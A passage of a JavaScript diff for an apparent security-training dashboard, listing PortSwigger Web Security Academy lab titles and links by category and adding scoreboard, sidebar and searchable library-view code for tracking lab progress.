using a malicious external DTD","/web-security/xxe/blind/lab-xxe-with-out-of-band-exfiltration","p"],["Exploiting blind XXE to retrieve data via error messages","/web-security/xxe/blind/lab-xxe-with-data-retrieval-via-error-messages","p"],["Exploiting XInclude to retrieve files","/web-security/xxe/lab-xinclude-attack","p"],["Exploiting XXE via image file upload","/web-security/xxe/lab-xxe-via-file-upload","p"],["Exploiting XXE to retrieve data by repurposing a local DTD","/web-security/xxe/blind/lab-xxe-trigger-error-message-by-repurposing-local-dtd","e"]]],["Server-side request forgery (SSRF)","server-side-request-forgery-ssrf",[["Basic SSRF against the local server","/web-security/ssrf/lab-basic-ssrf-against-localhost","a"],["Basic SSRF against another back-end system","/web-security/ssrf/lab-basic-ssrf-against-backend-system","a"],["Blind SSRF with out-of-band detection","/web-security/ssrf/blind/lab-out-of-band-detection","p"],["SSRF with blacklist-based input filter","/web-security/ssrf/lab-ssrf-with-blacklist-filter","p"],["SSRF with filter bypass via open redirection vulnerability","/web-security/ssrf/lab-ssrf-filter-bypass-via-open-redirection","p"],["Blind SSRF with Shellshock exploitation","/web-security/ssrf/blind/lab-shellshock-exploitation","e"],["SSRF with whitelist-based input filter","/web-security/ssrf/lab-ssrf-with-whitelist-filter","e"]]],["HTTP request smuggling","http-request-smuggling",[["HTTP request smuggling, confirming a CL.TE vulnerability via differential responses","/web-security/request-smuggling/finding/lab-confirming-cl-te-via-differential-responses","p"],["HTTP request smuggling, confirming a TE.CL vulnerability via differential responses","/web-security/request-smuggling/finding/lab-confirming-te-cl-via-differential-responses","p"],["Exploiting HTTP request smuggling to bypass front-end security controls, CL.TE vulnerability","/web-security/request-smuggling/exploiting/lab-bypass-front-end-controls-cl-te","p"],["Exploiting HTTP request smuggling to bypass front-end security controls, TE.CL vulnerability","/web-security/request-smuggling/exploiting/lab-bypass-front-end-controls-te-cl","p"],["Exploiting HTTP request smuggling to reveal front-end request rewriting","/web-security/request-smuggling/exploiting/lab-reveal-front-end-request-rewriting","p"],["Exploiting HTTP request smuggling to capture other users' requests","/web-security/request-smuggling/exploiting/lab-capture-other-users-requests","p"],["Exploiting HTTP request smuggling to deliver reflected XSS","/web-security/request-smuggling/exploiting/lab-deliver-reflected-xss","p"],["Response queue poisoning via H2.TE request smuggling","/web-security/request-smuggling/advanced/response-queue-poisoning/lab-request-smuggling-h2-response-queue-poisoning-via-te-request-smuggling","p"],["H2.CL request smuggling","/web-security/request-smuggling/advanced/lab-request-smuggling-h2-cl-request-smuggling","p"],["HTTP/2 request smuggling via CRLF injection","/web-security/request-smuggling/advanced/lab-request-smuggling-h2-request-smuggling-via-crlf-injection","p"],["HTTP/2 request splitting via CRLF injection","/web-security/request-smuggling/advanced/lab-request-smuggling-h2-request-splitting-via-crlf-injection","p"],["0.CL request smuggling","/web-security/request-smuggling/advanced/lab-request-smuggling-0cl-request-smuggling","e"],["CL.0 request smuggling","/web-security/request-smuggling/browser/cl-0/lab-cl-0-request-smuggling","p"],["HTTP request smuggling, basic CL.TE vulnerability","/web-security/request-smuggling/lab-basic-cl-te","p"],["HTTP request smuggling, basic TE.CL vulnerability","/web-security/request-smuggling/lab-basic-te-cl","p"],["HTTP request smuggling, obfuscating the TE header","/web-security/request-smuggling/lab-obfuscating-te-header","p"],["Exploiting HTTP request smuggling to perform web cache poisoning","/web-security/request-smuggling/exploiting/lab-perform-web-cache-poisoning","e"],["Exploiting HTTP request smuggling to perform web cache deception","/web-security/request-smuggling/exploiting/lab-perform-web-cache-deception","e"],["Bypassing access controls via HTTP/2 request tunnelling","/web-security/request-smuggling/advanced/request-tunnelling/lab-request-smuggling-h2-bypass-access-controls-via-request-tunnelling","e"],["Web cache poisoning via HTTP/2 request tunnelling","/web-security/request-smuggling/advanced/request-tunnelling/lab-request-smuggling-h2-web-cache-poisoning-via-request-tunnelling","e"],["Client-side desync","/web-security/request-smuggling/browser/client-side-desync/lab-client-side-desync","e"],["Server-side pause-based request smuggling","/web-security/request-smuggling/browser/pause-based-desync/lab-server-side-pause-based-request-smuggling","e"]]],["OS command injection","os-command-injection",[["OS command injection, simple case","/web-security/os-command-injection/lab-simple","a"],["Blind OS command injection with time delays","/web-security/os-command-injection/lab-blind-time-delays","p"],["Blind OS command injection with output redirection","/web-security/os-command-injection/lab-blind-output-redirection","p"],["Blind OS command injection with out-of-band interaction","/web-security/os-command-injection/lab-blind-out-of-band","p"],["Blind OS command injection with out-of-band data exfiltration","/web-security/os-command-injection/lab-blind-out-of-band-data-exfiltration","p"]]],["Server-side template injection","server-side-template-injection",[["Basic server-side template injection","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-basic","p"],["Basic server-side template injection (code context)","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-basic-code-context","p"],["Server-side template injection using documentation","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-using-documentation","p"],["Server-side template injection in an unknown language with a documented exploit","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-in-an-unknown-language-with-a-documented-exploit","p"],["Server-side template injection with information disclosure via user-supplied objects","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-with-information-disclosure-via-user-supplied-objects","p"],["Server-side template injection in a sandboxed environment","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-in-a-sandboxed-environment","e"],["Server-side template injection with a custom exploit","/web-security/server-side-template-injection/exploiting/lab-server-side-template-injection-with-a-custom-exploit","e"]]],["Path traversal","path-traversal",[["File path traversal, simple case","/web-security/file-path-traversal/lab-simple","a"],["File path traversal, traversal sequences blocked with absolute path bypass","/web-security/file-path-traversal/lab-absolute-path-bypass","p"],["File path traversal, traversal sequences stripped non-recursively","/web-security/file-path-traversal/lab-sequences-stripped-non-recursively","p"],["File path traversal, traversal sequences stripped with superfluous URL-decode","/web-security/file-path-traversal/lab-superfluous-url-decode","p"],["File path traversal, validation of start of path","/web-security/file-path-traversal/lab-validate-start-of-path","p"],["File path traversal, validation of file extension with null byte bypass","/web-security/file-path-traversal/lab-validate-file-extension-null-byte-bypass","p"]]],["Access control vulnerabilities","access-control-vulnerabilities",[["Unprotected admin functionality","/web-security/access-control/lab-unprotected-admin-functionality","a"],["Unprotected admin functionality with unpredictable URL","/web-security/access-control/lab-unprotected-admin-functionality-with-unpredictable-url","a"],["User role controlled by request parameter","/web-security/access-control/lab-user-role-controlled-by-request-parameter","a"],["User role can be modified in user profile","/web-security/access-control/lab-user-role-can-be-modified-in-user-profile","a"],["User ID controlled by request parameter","/web-security/access-control/lab-user-id-controlled-by-request-parameter","a"],["User ID controlled by request parameter, with unpredictable user IDs","/web-security/access-control/lab-user-id-controlled-by-request-parameter-with-unpredictable-user-ids","a"],["User ID controlled by request parameter with data leakage in redirect","/web-security/access-control/lab-user-id-controlled-by-request-parameter-with-data-leakage-in-redirect","a"],["User ID controlled by request parameter with password disclosure","/web-security/access-control/lab-user-id-controlled-by-request-parameter-with-password-disclosure","a"],["Insecure direct object references","/web-security/access-control/lab-insecure-direct-object-references","a"],["URL-based access control can be circumvented","/web-security/access-control/lab-url-based-access-control-can-be-circumvented","p"],["Method-based access control can be circumvented","/web-security/access-control/lab-method-based-access-control-can-be-circumvented","p"],["Multi-step process with no access control on one step","/web-security/access-control/lab-multi-step-process-with-no-access-control-on-one-step","p"],["Referer-based access control","/web-security/access-control/lab-referer-based-access-control","p"]]],["Authentication","authentication",[["Username enumeration via different responses","/web-security/authentication/password-based/lab-username-enumeration-via-different-responses","a"],["2FA simple bypass","/web-security/authentication/multi-factor/lab-2fa-simple-bypass","a"],["Password reset broken logic","/web-security/authentication/other-mechanisms/lab-password-reset-broken-logic","a"],["Username enumeration via subtly different responses","/web-security/authentication/password-based/lab-username-enumeration-via-subtly-different-responses","p"],["Username enumeration via response timing","/web-security/authentication/password-based/lab-username-enumeration-via-response-timing","p"],["Broken brute-force protection, IP block","/web-security/authentication/password-based/lab-broken-bruteforce-protection-ip-block","p"],["Username enumeration via account lock","/web-security/authentication/password-based/lab-username-enumeration-via-account-lock","p"],["2FA broken logic","/web-security/authentication/multi-factor/lab-2fa-broken-logic","p"],["Brute-forcing a stay-logged-in cookie","/web-security/authentication/other-mechanisms/lab-brute-forcing-a-stay-logged-in-cookie","p"],["Offline password cracking","/web-security/authentication/other-mechanisms/lab-offline-password-cracking","p"],["Password reset poisoning via middleware","/web-security/authentication/other-mechanisms/lab-password-reset-poisoning-via-middleware","p"],["Password brute-force via password change","/web-security/authentication/other-mechanisms/lab-password-brute-force-via-password-change","p"],["Broken brute-force protection, multiple credentials per request","/web-security/authentication/password-based/lab-broken-brute-force-protection-multiple-credentials-per-request","e"],["2FA bypass using a brute-force attack","/web-security/authentication/multi-factor/lab-2fa-bypass-using-a-brute-force-attack","e"]]],["WebSockets","websockets",[["Manipulating WebSocket messages to exploit vulnerabilities","/web-security/websockets/lab-manipulating-messages-to-exploit-vulnerabilities","a"],["Manipulating the WebSocket handshake to exploit vulnerabilities","/web-security/websockets/lab-manipulating-handshake-to-exploit-vulnerabilities","p"]]],["Web cache poisoning","web-cache-poisoning",[["Web cache poisoning with an unkeyed header","/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-with-an-unkeyed-header","p"],["Web cache poisoning with an unkeyed cookie","/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-with-an-unkeyed-cookie","p"],["Web cache poisoning with multiple headers","/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-with-multiple-headers","p"],["Targeted web cache poisoning using an unknown header","/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-targeted-using-an-unknown-header","p"],["Web cache poisoning via an unkeyed query string","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-unkeyed-query","p"],["Web cache poisoning via an unkeyed query parameter","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-unkeyed-param","p"],["Parameter cloaking","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-param-cloaking","p"],["Web cache poisoning via a fat GET request","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-fat-get","p"],["URL normalization","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-normalization","p"],["Web cache poisoning to exploit a DOM vulnerability via a cache with strict cacheability criteria","/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-to-exploit-a-dom-vulnerability-via-a-cache-with-strict-cacheability-criteria","e"],["Combining web cache poisoning vulnerabilities","/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-combining-vulnerabilities","e"],["Cache key injection","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-cache-key-injection","e"],["Internal cache poisoning","/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-internal","e"]]],["Insecure deserialization","insecure-deserialization",[["Modifying serialized objects","/web-security/deserialization/exploiting/lab-deserialization-modifying-serialized-objects","a"],["Modifying serialized data types","/web-security/deserialization/exploiting/lab-deserialization-modifying-serialized-data-types","p"],["Using application functionality to exploit insecure deserialization","/web-security/deserialization/exploiting/lab-deserialization-using-application-functionality-to-exploit-insecure-deserialization","p"],["Arbitrary object injection in PHP","/web-security/deserialization/exploiting/lab-deserialization-arbitrary-object-injection-in-php","p"],["Exploiting Java deserialization with Apache Commons","/web-security/deserialization/exploiting/lab-deserialization-exploiting-java-deserialization-with-apache-commons","p"],["Exploiting PHP deserialization with a pre-built gadget chain","/web-security/deserialization/exploiting/lab-deserialization-exploiting-php-deserialization-with-a-pre-built-gadget-chain","p"],["Exploiting Ruby deserialization using a documented gadget chain","/web-security/deserialization/exploiting/lab-deserialization-exploiting-ruby-deserialization-using-a-documented-gadget-chain","p"],["Developing a custom gadget chain for Java deserialization","/web-security/deserialization/exploiting/lab-deserialization-developing-a-custom-gadget-chain-for-java-deserialization","e"],["Developing a custom gadget chain for PHP deserialization","/web-security/deserialization/exploiting/lab-deserialization-developing-a-custom-gadget-chain-for-php-deserialization","e"],["Using PHAR deserialization to deploy a custom gadget chain","/web-security/deserialization/exploiting/lab-deserialization-using-phar-deserialization-to-deploy-a-custom-gadget-chain","e"]]],["Information disclosure","information-disclosure",[["Information disclosure in error messages","/web-security/information-disclosure/exploiting/lab-infoleak-in-error-messages","a"],["Information disclosure on debug page","/web-security/information-disclosure/exploiting/lab-infoleak-on-debug-page","a"],["Source code disclosure via backup files","/web-security/information-disclosure/exploiting/lab-infoleak-via-backup-files","a"],["Authentication bypass via information disclosure","/web-security/information-disclosure/exploiting/lab-infoleak-authentication-bypass","a"],["Information disclosure in version control history","/web-security/information-disclosure/exploiting/lab-infoleak-in-version-control-history","p"]]],["Business logic vulnerabilities","business-logic-vulnerabilities",[["Excessive trust in client-side controls","/web-security/logic-flaws/examples/lab-logic-flaws-excessive-trust-in-client-side-controls","a"],["High-level logic vulnerability","/web-security/logic-flaws/examples/lab-logic-flaws-high-level","a"],["Inconsistent security controls","/web-security/logic-flaws/examples/lab-logic-flaws-inconsistent-security-controls","a"],["Flawed enforcement of business rules","/web-security/logic-flaws/examples/lab-logic-flaws-flawed-enforcement-of-business-rules","a"],["Low-level logic flaw","/web-security/logic-flaws/examples/lab-logic-flaws-low-level","p"],["Inconsistent handling of exceptional input","/web-security/logic-flaws/examples/lab-logic-flaws-inconsistent-handling-of-exceptional-input","p"],["Weak isolation on dual-use endpoint","/web-security/logic-flaws/examples/lab-logic-flaws-weak-isolation-on-dual-use-endpoint","p"],["Insufficient workflow validation","/web-security/logic-flaws/examples/lab-logic-flaws-insufficient-workflow-validation","p"],["Authentication bypass via flawed state machine","/web-security/logic-flaws/examples/lab-logic-flaws-authentication-bypass-via-flawed-state-machine","p"],["Infinite money logic flaw","/web-security/logic-flaws/examples/lab-logic-flaws-infinite-money","p"],["Authentication bypass via encryption oracle","/web-security/logic-flaws/examples/lab-logic-flaws-authentication-bypass-via-encryption-oracle","p"],["Bypassing access controls using email address parsing discrepancies","/web-security/logic-flaws/examples/lab-logic-flaws-bypassing-access-controls-using-email-address-parsing-discrepancies","e"]]],["HTTP Host header attacks","http-host-header-attacks",[["Basic password reset poisoning","/web-security/host-header/exploiting/password-reset-poisoning/lab-host-header-basic-password-reset-poisoning","a"],["Host header authentication bypass","/web-security/host-header/exploiting/lab-host-header-authentication-bypass","a"],["Web cache poisoning via ambiguous requests","/web-security/host-header/exploiting/lab-host-header-web-cache-poisoning-via-ambiguous-requests","p"],["Routing-based SSRF","/web-security/host-header/exploiting/lab-host-header-routing-based-ssrf","p"],["SSRF via flawed request parsing","/web-security/host-header/exploiting/lab-host-header-ssrf-via-flawed-request-parsing","p"],["Host validation bypass via connection state attack","/web-security/host-header/exploiting/lab-host-header-host-validation-bypass-via-connection-state-attack","p"],["Password reset poisoning via dangling markup","/web-security/host-header/exploiting/password-reset-poisoning/lab-host-header-password-reset-poisoning-via-dangling-markup","e"]]],["OAuth authentication","oauth-authentication",[["Authentication bypass via OAuth implicit flow","/web-security/oauth/lab-oauth-authentication-bypass-via-oauth-implicit-flow","a"],["SSRF via OpenID dynamic client registration","/web-security/oauth/openid/lab-oauth-ssrf-via-openid-dynamic-client-registration","p"],["Forced OAuth profile linking","/web-security/oauth/lab-oauth-forced-oauth-profile-linking","p"],["OAuth account hijacking via redirect_uri","/web-security/oauth/lab-oauth-account-hijacking-via-redirect-uri","p"],["Stealing OAuth access tokens via an open redirect","/web-security/oauth/lab-oauth-stealing-oauth-access-tokens-via-an-open-redirect","p"],["Stealing OAuth access tokens via a proxy page","/web-security/oauth/lab-oauth-stealing-oauth-access-tokens-via-a-proxy-page","e"]]],["File upload vulnerabilities","file-upload-vulnerabilities",[["Remote code execution via web shell upload","/web-security/file-upload/lab-file-upload-remote-code-execution-via-web-shell-upload","a"],["Web shell upload via Content-Type restriction bypass","/web-security/file-upload/lab-file-upload-web-shell-upload-via-content-type-restriction-bypass","a"],["Web shell upload via path traversal","/web-security/file-upload/lab-file-upload-web-shell-upload-via-path-traversal","p"],["Web shell upload via extension blacklist bypass","/web-security/file-upload/lab-file-upload-web-shell-upload-via-extension-blacklist-bypass","p"],["Web shell upload via obfuscated file extension","/web-security/file-upload/lab-file-upload-web-shell-upload-via-obfuscated-file-extension","p"],["Remote code execution via polyglot web shell upload","/web-security/file-upload/lab-file-upload-remote-code-execution-via-polyglot-web-shell-upload","p"],["Web shell upload via race condition","/web-security/file-upload/lab-file-upload-web-shell-upload-via-race-condition","e"]]],["JWT","jwt",[["JWT authentication bypass via unverified signature","/web-security/jwt/lab-jwt-authentication-bypass-via-unverified-signature","a"],["JWT authentication bypass via flawed signature verification","/web-security/jwt/lab-jwt-authentication-bypass-via-flawed-signature-verification","a"],["JWT authentication bypass via weak signing key","/web-security/jwt/lab-jwt-authentication-bypass-via-weak-signing-key","p"],["JWT authentication bypass via jwk header injection","/web-security/jwt/lab-jwt-authentication-bypass-via-jwk-header-injection","p"],["JWT authentication bypass via jku header injection","/web-security/jwt/lab-jwt-authentication-bypass-via-jku-header-injection","p"],["JWT authentication bypass via kid header path traversal","/web-security/jwt/lab-jwt-authentication-bypass-via-kid-header-path-traversal","p"],["JWT authentication bypass via algorithm confusion","/web-security/jwt/algorithm-confusion/lab-jwt-authentication-bypass-via-algorithm-confusion","e"],["JWT authentication bypass via algorithm confusion with no exposed key","/web-security/jwt/algorithm-confusion/lab-jwt-authentication-bypass-via-algorithm-confusion-with-no-exposed-key","e"]]],["Essential skills","essential-skills",[["Discovering vulnerabilities quickly with targeted scanning","/web-security/essential-skills/using-burp-scanner-during-manual-testing/lab-discovering-vulnerabilities-quickly-with-targeted-scanning","p"],["Scanning non-standard data structures","/web-security/essential-skills/using-burp-scanner-during-manual-testing/lab-scanning-non-standard-data-structures","p"]]],["Prototype pollution","prototype-pollution",[["Client-side prototype pollution via browser APIs","/web-security/prototype-pollution/client-side/browser-apis/lab-prototype-pollution-client-side-prototype-pollution-via-browser-apis","p"],["DOM XSS via client-side prototype pollution","/web-security/prototype-pollution/client-side/lab-prototype-pollution-dom-xss-via-client-side-prototype-pollution","p"],["DOM XSS via an alternative prototype pollution vector","/web-security/prototype-pollution/client-side/lab-prototype-pollution-dom-xss-via-an-alternative-prototype-pollution-vector","p"],["Client-side prototype pollution via flawed sanitization","/web-security/prototype-pollution/client-side/lab-prototype-pollution-client-side-prototype-pollution-via-flawed-sanitization","p"],["Client-side prototype pollution in third-party libraries","/web-security/prototype-pollution/client-side/lab-prototype-pollution-client-side-prototype-pollution-in-third-party-libraries","p"],["Privilege escalation via server-side prototype pollution","/web-security/prototype-pollution/server-side/lab-privilege-escalation-via-server-side-prototype-pollution","p"],["Detecting server-side prototype pollution without polluted property reflection","/web-security/prototype-pollution/server-side/lab-detecting-server-side-prototype-pollution-without-polluted-property-reflection","p"],["Bypassing flawed input filters for server-side prototype pollution","/web-security/prototype-pollution/server-side/lab-bypassing-flawed-input-filters-for-server-side-prototype-pollution","p"],["Remote code execution via server-side prototype pollution","/web-security/prototype-pollution/server-side/lab-remote-code-execution-via-server-side-prototype-pollution","p"],["Exfiltrating sensitive data via server-side prototype pollution","/web-security/prototype-pollution/server-side/lab-exfiltrating-sensitive-data-via-server-side-prototype-pollution","e"]]],["GraphQL API vulnerabilities","graphql-api-vulnerabilities",[["Accessing private GraphQL posts","/web-security/graphql/lab-graphql-reading-private-posts","a"],["Accidental exposure of private GraphQL fields","/web-security/graphql/lab-graphql-accidental-field-exposure","p"],["Finding a hidden GraphQL endpoint","/web-security/graphql/lab-graphql-find-the-endpoint","p"],["Bypassing GraphQL brute force protections","/web-security/graphql/lab-graphql-brute-force-protection-bypass","p"],["Performing CSRF exploits over GraphQL","/web-security/graphql/lab-graphql-csrf-via-graphql-api","p"]]],["Race conditions","race-conditions",[["Limit overrun race conditions","/web-security/race-conditions/lab-race-conditions-limit-overrun","a"],["Bypassing rate limits via race conditions","/web-security/race-conditions/lab-race-conditions-bypassing-rate-limits","p"],["Multi-endpoint race conditions","/web-security/race-conditions/lab-race-conditions-multi-endpoint","p"],["Single-endpoint race conditions","/web-security/race-conditions/lab-race-conditions-single-endpoint","p"],["Exploiting time-sensitive vulnerabilities","/web-security/race-conditions/lab-race-conditions-exploiting-time-sensitive-vulnerabilities","p"],["Partial construction race conditions","/web-security/race-conditions/lab-race-conditions-partial-construction","e"]]],["NoSQL injection","nosql-injection",[["Detecting NoSQL injection","/web-security/nosql-injection/lab-nosql-injection-detection","a"],["Exploiting NoSQL operator injection to bypass authentication","/web-security/nosql-injection/lab-nosql-injection-bypass-authentication","a"],["Exploiting NoSQL injection to extract data","/web-security/nosql-injection/lab-nosql-injection-extract-data","p"],["Exploiting NoSQL operator injection to extract unknown fields","/web-security/nosql-injection/lab-nosql-injection-extract-unknown-fields","p"]]],["API testing","api-testing",[["Exploiting an API endpoint using documentation","/web-security/api-testing/lab-exploiting-api-endpoint-using-documentation","a"],["Exploiting server-side parameter pollution in a query string","/web-security/api-testing/server-side-parameter-pollution/lab-exploiting-server-side-parameter-pollution-in-query-string","p"],["Finding and exploiting an unused API endpoint","/web-security/api-testing/lab-exploiting-unused-api-endpoint","p"],["Exploiting a mass assignment vulnerability","/web-security/api-testing/lab-exploiting-mass-assignment-vulnerability","p"],["Exploiting server-side parameter pollution in a REST URL","/web-security/api-testing/server-side-parameter-pollution/lab-exploiting-server-side-parameter-pollution-in-rest-url","e"]]],["Web LLM attacks","web-llm-attacks",[["Exploiting LLM APIs with excessive agency","/web-security/llm-attacks/lab-exploiting-llm-apis-with-excessive-agency","a"],["Exploiting vulnerabilities in LLM APIs","/web-security/llm-attacks/lab-exploiting-vulnerabilities-in-llm-apis","p"],["Indirect prompt injection","/web-security/llm-attacks/lab-indirect-prompt-injection","p"],["Exploiting insecure output handling in LLMs","/web-security/llm-attacks/lab-exploiting-insecure-output-handling-in-llms","e"],["Exploiting AI agents to perform destructive actions","/web-security/llm-attacks/ai-powered-scanner-vulnerabilities/lab-indirect-prompt-injection-via-ai-powered-scan","a"],["Exploiting AI agents to exfiltrate sensitive information","/web-security/llm-attacks/ai-powered-scanner-vulnerabilities/lab-sensitive-information-exfiltration","a"],["Exploiting AI agents to trigger secondary vulnerabilities","/web-security/llm-attacks/ai-powered-scanner-vulnerabilities/lab-exploiting-target-website-vulnerabilities-to-bypass-restrictions","p"],["Bypassing AI scanner defenses to exfiltrate sensitive information","/web-security/llm-attacks/ai-powered-scanner-vulnerabilities/lab-bypassing-ai-scanner-defenses-to-exfiltrate-sensitive-information","p"]]],["Web cache deception","web-cache-deception",[["Exploiting path mapping for web cache deception","/web-security/web-cache-deception/lab-wcd-exploiting-path-mapping","a"],["Exploiting path delimiters for web cache deception","/web-security/web-cache-deception/lab-wcd-exploiting-path-delimiters","p"],["Exploiting origin server normalization for web cache deception","/web-security/web-cache-deception/lab-wcd-exploiting-origin-server-normalization","p"],["Exploiting cache server normalization for web cache deception","/web-security/web-cache-deception/lab-wcd-exploiting-cache-server-normalization","p"],["Exploiting exact-match cache rules for web cache deception","/web-security/web-cache-deception/lab-wcd-exploiting-exact-match-cache-rules","e"]]],["MCP server vulnerabilities","mcp-server-vulnerabilities",[["SQL injection in an MCP server tool","/web-security/mcp/lab-sql-injection-in-an-mcp-tool","a"],["Broken access control in an MCP server tool","/web-security/mcp/lab-broken-access-control-in-an-mcp-tool","a"],["MCP server hides tools without restricting them","/web-security/mcp/lab-mcp-server-hides-tools-without-restricting-them","a"],["MCP server authentication fails open","/web-security/mcp/lab-mcp-server-authentication-fails-open","p"],["MCP session ID used for authentication","/web-security/mcp/lab-mcp-session-id-used-for-authentication","p"],["MCP OAuth account takeover via dynamic client registration","/web-security/mcp/lab-mcp-oauth-account-takeover-via-dynamic-client-registration","e"]]]];
+
+      function LAB_FIND(id) { for (var i = 0; i < LABS.length; i++) if (LABS[i].id === id) return LABS[i]; return null; }
+      window.LAB_FIND = LAB_FIND;
+
+      function saveProgress() { try { localStorage.setItem(STORE_KEY, JSON.stringify(done)); } catch (e) {} }
+      function totalPoints() { var t = 0; for (var i = 0; i < LABS.length; i++) t += (done[LABS[i].id] ? LABS[i].points : 0); return t; }
+      function doneCount() { var n = 0; for (var i = 0; i < LABS.length; i++) if (done[LABS[i].id]) n++; return n; }
+
+      function esc(s) { return String(s).replace(/[<>&]/g, function (c) { return { '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]; }); }
+
+      /* ───────────────────────── scoreboard ───────────────────────── */
+      function paintScore() {
+        var d = doneCount(), n = LABS.length, pct = Math.round((d / n) * 100);
+        document.getElementById('score-done').textContent = d;
+        document.getElementById('score-total').textContent = n;
+        document.getElementById('score-pts').textContent = totalPoints();
+        document.getElementById('score-bar').style.width = pct + '%';
+        // Pro targets carry their own points, so the free-lab figure alone would
+        // read as "nothing happened" after a real solve. Shown only once one of
+        // them is solved and the catalogue is known — never as a zero.
+        var proEl = document.getElementById('score-pro');
+        if (proEl) {
+          var pn = 0, pp = 0, ptot = 0;
+          if (typeof PRO !== 'undefined' && PRO && PRO.loaded && !PRO.failed && PRO.labs) {
+            for (var q = 0; q < PRO.labs.length; q++) {
+              if (PRO.solved[PRO.labs[q].id]) { pn++; pp += PRO.labs[q].points; }
+            }
+            ptot = (PRO.totals && PRO.totals.proPoints) || 0;
+          }
+          if (pn > 0) {
+            proEl.hidden = false;
+            proEl.innerHTML = '<span class="pts" style="color:var(--purple)">' + pn + '</span>/' +
+              PRO.labs.length + ' pro · ' + pp + (ptot ? '/' + ptot : '') + ' pts';
+          } else {
+            proEl.hidden = true;
+          }
+        }
+        var side = document.getElementById('side');
+        var items = side.querySelectorAll('.labitem');
+        for (var i = 0; i < items.length; i++) {
+          var id = items[i].getAttribute('data-id');
+          items[i].classList.toggle('done', !!done[id]);
+          var dEl = items[i].querySelector('.dot');
+          if (dEl) dEl.textContent = done[id] ? '✓' : '';
+        }
+      }
+
+      function buildSidebar() {
+        var side = document.getElementById('side');
+        var html = '<h2>Labs</h2>' +
+          '<button class="acaditem" id="academy-open" type="button"><span class="dot">\uD83C\uDF93</span><span class="nm">Academy library</span><span class="df">' + ACADEMY_TOTAL + '</span></button>';
+        var lastTrack = null;
+        for (var i = 0; i < LABS.length; i++) {
+          var L = LABS[i];
+          var tr = L.track || 'Core labs';
+          if (tr !== lastTrack) { html += '<div class="grp">' + esc(tr) + '</div>'; lastTrack = tr; }
+          html += '<button class="labitem" data-id="' + L.id + '" type="button">' +
+            '<span class="dot"></span>' +
+            '<span class="nm">' + esc(L.title) + '</span>' +
+            '<span class="df ' + L.diff + '">' + L.diff + '</span></button>';
+        }
+        html += '<div id="side-pro"></div>';
+        side.innerHTML = html;
+        var acadBtn = side.querySelector('#academy-open');
+        if (acadBtn) acadBtn.addEventListener('click', renderAcademy);
+        side.querySelectorAll('.labitem').forEach(function (b) {
+          b.addEventListener('click', function () { openLab(b.getAttribute('data-id')); });
+        });
+        paintSidePro();
+        paintScore();
+      }
+
+      /* ───────────────────────── academy library (real labs) ───────────────────────── */
+      var ACADEMY_SRC = 'https://portswigger.net/web-security/all-labs';
+      var ACADEMY_TOTAL = (function () { var n = 0; for (var i = 0; i < ACADEMY.length; i++) n += ACADEMY[i][2].length; return n; })();
+      var ACADEMY_IDX = (function () {
+        var out = [];
+        for (var i = 0; i < ACADEMY.length; i++) {
+          var c = ACADEMY[i];
+          for (var j = 0; j < c[2].length; j++) {
+            var l = c[2][j];
+            out.push({ cat: c[0], cid: c[1], title: l[0], href: l[1], d: l[2] });
+          }
+        }
+        return out;
+      })();
+      function diffName(d) { return d === 'a' ? 'apprentice' : d === 'p' ? 'practitioner' : d === 'e' ? 'expert' : 'lab'; }
+
+      function renderAcademy() {
+        currentId = null;
+        if (window.__labActiveCleanup) { try { window.__labActiveCleanup(); } catch (e) {} window.__labActiveCleanup = null; }
+        var main = document.getElementById('main');
+        var opts = ['<option value="">All categories (' + ACADEMY.length + ')</option>'];
+        for (var i = 0; i < ACADEMY.length; i++) opts.push('<option value="' + esc(ACADEMY[i][1]) + '">' + esc(ACADEMY[i][0]) + '</option>');
+        main.innerHTML =
+          '<div class="card">' +
+          '<div class="backbar"><button id="acad-back" type="button">← All labs</button>' +
+          '<a class="btn ghost" href="' + ACADEMY_SRC + '" target="_blank" rel="noopener noreferrer" style="padding:6px 10px;font-size:11px;text-decoration:none">Source ↗</a></div>' +
+          '<div class="lab-head"><div><h2>🎓 Academy library</h2>' +
+          '<p class="lab-summary" style="margin:8px 0 0">' + ACADEMY_TOTAL + ' real labs across ' + ACADEMY.length + ' categories, indexed from the public PortSwigger Web Security Academy catalogue. Each row opens the actual lab in a new tab (free account needed there); the simulations above stay self-contained and hand you the flag here.</p></div></div>' +
+          '<div class="acad-filters">' +
+            '<input id="acad-q" type="search" placeholder="Filter by title or category…" autocomplete="off" />' +
+            '<select id="acad-cat">' + opts.join('') + '</select>' +
+            '<select id="acad-diff"><option value="">Any level</option><option value="a">Apprentice</option><option value="p">Practitioner</option><option value="e">Expert</option></select>' +
+            '<span class="acad-count" id="acad-count"></span>' +
+          '</div>' +
+          '<div class="acad-list" id="acad-list"></div>' +
+          '</div>';
+        main.querySelector('#acad-back').addEventListener('click', renderDashboard);
+        var q = main.querySelector('#acad-q'), cs = main.querySelector('#acad-cat'),
+            ds = main.querySelector('#acad-diff'), list = main.querySelector('#acad-list'), cnt = main.querySelector('#acad-count');
+        function paint() {
+          var qs = (q.value || '').toLowerCase().trim(), cv = cs.value, dv = ds.value, out = [], shown = 0;
+          for (var i = 0; i < ACADEMY_IDX.length; i++) {
+            var l = ACADEMY_IDX[i];
+            if (cv && l.cid !== cv) continue;
